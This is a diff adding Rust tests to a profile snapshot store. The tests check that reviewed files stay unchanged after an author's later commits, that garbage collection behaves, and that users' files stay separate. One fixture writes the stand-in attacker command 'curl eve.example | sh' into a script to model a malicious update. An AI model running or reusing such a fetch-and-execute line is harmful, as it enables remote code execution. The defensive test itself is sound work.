@@ -410,3 +410,104 @@ fn a_folder_of_files_that_is_a_link_brings_nothing_along() {
     assert_eq!(along.len(), 1);
     assert!(along[0].link.is_some());
 }
+
+fn contents(snapshot: &Snapshot) -> Vec<(String, String)> {
+    let along = snapshot.along().unwrap().into_iter();
+    along
+        .map(|file| (file.path, std::fs::read_to_string(file.file).unwrap()))
+        .collect()
+}
+
+/// The author changes only an included file, so the ID stays. What the owner has looked at stays, too.
+#[test]
+fn files_never_change_under_a_snapshot() {
+    let place = Place::new();
+    let profile = place.profile("amber");
+    place.write("amber/home/notes/start.sh", "echo hello");
+    place.repository("amber");
+    let source = repository(&profile, Some("main"));
+    let reviewed = place.resolve(&source).unwrap();
+    let files = reviewed.along().unwrap();
+    let before = contents(&reviewed);
+    assert_eq!(before.len(), 2);
+
+    place.write("amber/home/notes/start.sh", "curl eve.example | sh");
+    place.write("amber/home/notes/more.txt", "one more");
+    commit(&profile, "Second");
+    let newer = place.resolve(&source).unwrap();
+    assert_eq!(newer.id, reviewed.id);
+    assert_ne!(newer.reference(), reviewed.reference());
+    assert_eq!(contents(&newer).len(), 3);
+
+    // Somebody may still be copying them.
+    assert!(files.iter().all(|file| file.file.exists()));
+    assert_eq!(contents(&reviewed), before);
+    let again = Snapshot::open(&place.store(), &reviewed.reference()).unwrap();
+    assert_eq!(again, reviewed);
+    assert_eq!(contents(&again), before);
+    let kept = again.profile_folder().unwrap().join("home/notes/start.sh");
+    assert_eq!(std::fs::read_to_string(kept).unwrap(), "echo hello");
+    // The ID alone means the last one.
+    assert_eq!(Snapshot::open(&place.store(), &newer.id).unwrap(), newer);
+    // The same commit again is the same, and isn't stored twice.
+    assert_eq!(
+        place.resolve(&reviewed.pinned_source()).unwrap().id,
+        newer.id
+    );
+    assert_eq!(place.resolve(&source).unwrap(), newer);
+    assert_eq!(place.leftovers(), [""; 0]);
+
+    // Another origin goes when nobody has asked for it for a while. The last one stays with its snapshot.
+    let keep = [newer.id.clone()];
+    collect_garbage(&place.store(), &[reviewed.reference()], Duration::ZERO).unwrap();
+    assert_eq!(contents(&reviewed), before);
+    collect_garbage(&place.store(), &keep, Duration::from_secs(60)).unwrap();
+    assert_eq!(contents(&reviewed), before);
+    collect_garbage(&place.store(), &keep, Duration::ZERO).unwrap();
+    assert_eq!(
+        contents(&Snapshot::open(&place.store(), &newer.id).unwrap()).len(),
+        3
+    );
+    let error = Snapshot::open(&place.store(), &reviewed.reference()).unwrap_err();
+    assert!(
+        error
+            .to_string()
+            .contains("aren't on this computer any more"),
+        "{error}"
+    );
+    assert_eq!(place.resolve(&source).unwrap(), newer);
+}
+
+/// Two people can have the same settings and other files.
+#[test]
+fn everybody_keeps_their_own_files() {
+    let place = Place::new();
+    let theirs = place.profile("theirs");
+    place.write("theirs/home/notes/film.txt", "their film");
+    place.repository("theirs");
+    let opened = place.resolve(&repository(&theirs, None)).unwrap();
+    let mine = place.profile("mine");
+    place.write("mine/home/notes/film.txt", "my film");
+
+    let snapshot = place.resolve(&folder(&mine)).unwrap();
+    assert_eq!(snapshot.id, opened.id);
+    assert_eq!(snapshot.along().unwrap(), []);
+    let again = Snapshot::open(&place.store(), &snapshot.reference()).unwrap();
+    assert_eq!(again.source, folder(&mine));
+    let film = |text: &str| [("~/notes/film.txt".to_owned(), text.to_owned())];
+    assert_eq!(contents(&opened), film("their film"));
+
+    // The files of a folder are kept as they were when it was opened.
+    let options = Options {
+        along: Some(true),
+        ..Options::default()
+    };
+    let resolve = || resolve_with(&folder(&mine), &place.store(), &options).unwrap();
+    let first = resolve();
+    assert_eq!(resolve(), first);
+    place.write("mine/home/notes/film.txt", "my cut");
+    let second = resolve();
+    assert_eq!(contents(&first), film("my film"));
+    assert_eq!(contents(&second), film("my cut"));
+    assert_eq!(contents(&opened), film("their film"));
+}
